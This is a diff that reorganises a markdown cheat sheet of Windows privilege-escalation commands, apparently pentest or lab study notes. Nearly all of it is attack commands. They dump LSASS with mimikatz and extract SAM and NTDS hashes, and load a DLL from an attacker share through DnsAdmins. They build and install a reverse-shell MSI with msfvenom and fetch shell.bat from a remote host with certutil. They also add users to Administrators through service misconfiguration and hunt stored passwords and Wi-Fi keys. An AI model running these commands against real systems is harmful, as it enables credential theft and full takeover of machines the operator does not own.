@@ -12,8 +12,9 @@ Local privilege escalation on Windows: going from an initial foothold (standard 
 - Always check for AlwaysInstallElevated, weak service/registry ACLs, unquoted service paths, and writable scheduled-task scripts: these are the "low hanging fruit."
 
 ## Tools & Commands
+### Situational Awareness
+
 ```
-# --- Situational Awareness ---
 whoami /priv                          # current privileges
 whoami /groups                        # current group memberships
 whoami /all
@@ -30,71 +31,110 @@ route print
 Get-MpComputerStatus                  # Defender status
 Get-AppLockerPolicy -Effective -Xml
 Test-AppLockerPolicy -Policy (Get-AppLockerPolicy -Effective) -Path <file>
+```
 
-# --- Users / groups / policy ---
+### Users / groups / policy
+
+```
 query user
 net user
 net user <name>
 net localgroup
 net localgroup administrators
 net accounts                          # password policy
+```
 
-# --- Processes / pipes ---
+### Processes / pipes
+
+```
 .\PipeList.exe /accepteula
 gci \\.\pipe\ | select Name
 accesschk.exe -accepteula \\.\pipe\<name> -v
+```
 
-# --- SeImpersonate / JuicyPotato ---
+### SeImpersonate / JuicyPotato
+
+```
 JuicyPotato.exe -l 9999 -p c:\windows\system32\cmd.exe -a "/c <cmd>" -t *
 PrintSpoofer.exe -i -c cmd            # Server 2019 / Win10 1809+ successor
+```
 
-# --- SeDebugPrivilege / LSASS dump ---
+### SeDebugPrivilege / LSASS dump
+
+```
 procdump.exe -ma lsass.exe lsass.dmp
 mimikatz # sekurlsa::minidump lsass.dmp
 mimikatz # sekurlsa::logonpasswords
+```
 
-# --- SeTakeOwnershipPrivilege ---
+### SeTakeOwnershipPrivilege
+
+```
 takeown /f C:\path\to\file
 icacls C:\path\to\file /grant <user>:F
+```
 
-# --- Backup Operators (SeBackup/SeRestore) ---
+### Backup Operators (SeBackup/SeRestore)
+
+```
 reg save hklm\sam sam.bak
 reg save hklm\system system.bak
 diskshadow.exe                        # shadow copy to grab locked NTDS.dit
 robocopy /B <src> <dst>               # bypasses ACLs with SeBackup
 secretsdump.py -sam sam.bak -system system.bak LOCAL
 secretsdump.py -ntds ntds.dit -system system.bak LOCAL
+```
 
-# --- Event Log Readers ---
+### Event Log Readers
+
+```
 wevtutil qe Security /rd:true /f:text | findstr /i "/user"
 Get-WinEvent -LogName Security | ? {$_.Id -eq 4688}
+```
 
-# --- DnsAdmins ---
+### DnsAdmins
+
+```
 dnscmd.exe /config /serverlevelplugindll \\<attacker>\share\adduser.dll
 sc.exe sdshow DNS
 sc stop dns & sc start dns
 reg delete "HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters" /v ServerLevelPluginDll /f
+```
 
-# --- Print Operators (Capcom.sys / SeLoadDriverPrivilege) ---
+### Print Operators (Capcom.sys / SeLoadDriverPrivilege)
+
+```
 reg add HKCU\System\CurrentControlSet\CAPCOM /f
 ExploitCapcom.exe
+```
 
-# --- Server Operators ---
+### Server Operators
+
+```
 sc qc <service>
 sc config <service> binPath= "cmd /c net localgroup Administrators <user> /add"
 sc start <service>
+```
 
-# --- UAC bypass ---
+### UAC bypass
+
+```
 [environment]::OSVersion.Version
 # generate payload DLL matching UACMe technique, place in writable path, trigger auto-elevating binary
+```
 
-# --- Weak permissions ---
+### Weak permissions
+
+```
 accesschk.exe -uwcqv "Authenticated Users" *      # services
 accesschk.exe -kwqsu hklm\System\CurrentControlSet\services
 wmic service get name,displayname,pathname,startmode  # unquoted paths
 Get-CimInstance Win32_StartupCommand
+```
 
-# --- Credential hunting ---
+### Credential hunting
+
+```
 findstr /SIM /C:"password" *.config *.xml *.txt
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"   # AutoLogon creds
 reg query HKCU\Software\SimonTatham\PuTTY\Sessions
@@ -105,24 +145,36 @@ cmdkey /list
 Import-Module .\SessionGopher.ps1; Invoke-SessionGopher -Target <host>
 netsh wlan show profile
 netsh wlan show profile <name> key=clear
+```
 
-# --- AlwaysInstallElevated ---
+### AlwaysInstallElevated
+
+```
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 msfvenom -p windows/shell_reverse_tcp lhost=<ip> lport=<port> -f msi > aie.msi
 msiexec /i aie.msi /quiet /qn /norestart
+```
 
-# --- certutil (LOLBAS file transfer) ---
+### certutil (LOLBAS file transfer)
+
+```
 certutil.exe -urlcache -split -f http://<ip>/shell.bat shell.bat
 certutil -encode file1 encodedfile
 certutil -decode encodedfile file2
+```
 
-# --- Kernel exploit enumeration ---
+### Kernel exploit enumeration
+
+```
 Windows-Exploit-Suggester.py --update
 Windows-Exploit-Suggester.py --database <db>.xls --systeminfo info.txt
 Sherlock.ps1 ; Find-AllVulns
+```
 
-# --- Mount VMDK/VHDX for offline attack ---
+### Mount VMDK/VHDX for offline attack
+
+```
 guestmount -a disk.vmdk -i --ro /mnt/vmdk
 guestmount --add disk.vhdx --ro /mnt/vhdx/ -m /dev/sda1
 ```
